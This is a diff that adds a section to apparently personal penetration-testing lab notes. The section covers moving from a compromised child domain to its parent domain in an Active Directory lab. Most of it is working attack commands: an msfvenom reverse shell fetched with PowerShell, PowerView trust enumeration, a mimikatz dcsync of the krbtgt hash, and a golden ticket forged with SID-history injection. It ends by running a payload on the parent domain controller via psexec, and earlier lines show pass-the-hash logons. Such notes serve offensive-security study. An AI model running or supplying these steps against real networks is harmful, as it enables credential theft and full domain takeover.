@@ -155,3 +155,69 @@ proxychains poetry run cme smb 192.168.98.2 -u corpmngr -H :<ntlm-hash>
 proxychains poetry run cme smb 192.168.98.120 -u corpmngr -H :<ntlm-hash> #pwned!
 proxychains psexec.py 'child/corpmngr@192.168.98.120' -hashes :<ntlm-hash> #logon to corpmngr
 ```
+
+### Moving child DC to parent DC
+```sh
+msfvenom to get revshell
+cd into corphead and iwr the revshell via powershell
+#now we have a stabilised reshell
+#Download PowerView.ps1 as pv.ps1
+import-module .\pv.ps1
+Get-ADTrust -Filter * #check if AD modules are installed ->then we don't need powerview anyways our goal is to find the relation between child and parent domain (if exists)
+#direction is bidirectional , name is warfare.corp (parent domain) source is  child warfare corp and it is trustedDomain
+Get-DomainTrust -Filter * #sourcename is child.warfare.corp, targetName is warfare.corp, child->parent, parent->child bidirectional
+Get-ADForest
+(Get-ADForest).Domains
+#trust direction is both ways
+net localgroup Administrators #reveals that corpmngr is local admin, so we can get the ticket so we just dump domain user creds along with kerbtgt hash
+#child -> parent
+#1. admin priv on child corpmngr (localadmin or domain admin)
+#only the user which is local admin in that child machine can dump the kerbtgt hash
+#any other admin user on other machine cannot do that
+#corpmngr is already the local admin
+#in the same venv as psexc.py we have secretsdump.py run it on 'child/corpmngr@192.168.98.120 with the ntlm hash just like before, it can take some time till then exec mimi.exe on corphead
+#once we get kerbtgt hash we require SID of both child and parent machine
+## if you don't get kerbtgt directly try this way
+mimi.exe (in cmd not powershell)
+lsadump::dcsync /domain:child.warfare.corp /user:krbtgt
+# get the kerbtgt nthash and the kerbtgt aes256
+# kerbtgt aes256-cts-hmac-sha1-96
+
+#now get the SID of both child and parent (unique identifier)
+# dump SID of child and parent
+# then dump SID history injection
+import-module .\pv.ps1 
+#using ad modules itself gives
+Get-ADDomain -Server child.warfare.corp #this gives child SID
+#ParentDomain warfare.corp
+#copy the DomainSID
+#using powerview
+Get-DomainSID -Domain warfare.corp #this gives parent SID
+
+#for more info
+Get-NetForestDomain #this gives cdc.child.warfare.corp CHILD and dc01.warfare.corp PARENT 
+(Get-NetForestDomain).DomainControllers
+
+#inject the SID of the parent into the child using mimikatz
+#golden ticket SID history injection
+#write this in your kate/notepad
+kerberos::golden /user:Administrator /domain:child.warfare.corp /sid:<sid of child> /sids:<sid of parent>-519 /
+aes256:<aeshash> /startoffset:-5 /endin:600 /renew: 10080 /ptt
+
+#add rid value of 519 to sid of parent
+
+#exit mimikatz 
+klist
+dir \\dc01.warfare.corp\C$ #trying to access directory of domain controller
+#access denied so we proceed to mimikatz and paste the kate/notepad content
+# Golden ticket for 'Administrator @ child.warfare.corp' successfully submitted to the current session
+#note that Administrator is a new user having backward compatibility with the child
+dir \\dc01.warfare.corp\C$ # access is successful
+klist #now the klist changes with Administrator @ child.warfare.corp
+ps.exe -accepteula \\dc01.warfare.cop cmd.exe #this might not work
+#we will create a new msfvenom ninary called drev and execute it
+copy drev.exe \\dc01.warfare.corp\C$\drev.exe
+ps.exe -d \\dc01.warfare.corp cmd /c "C:\drev.exe"
+#this makes us access inside the domain controller
+#think about the AV issues throughout the process
+```
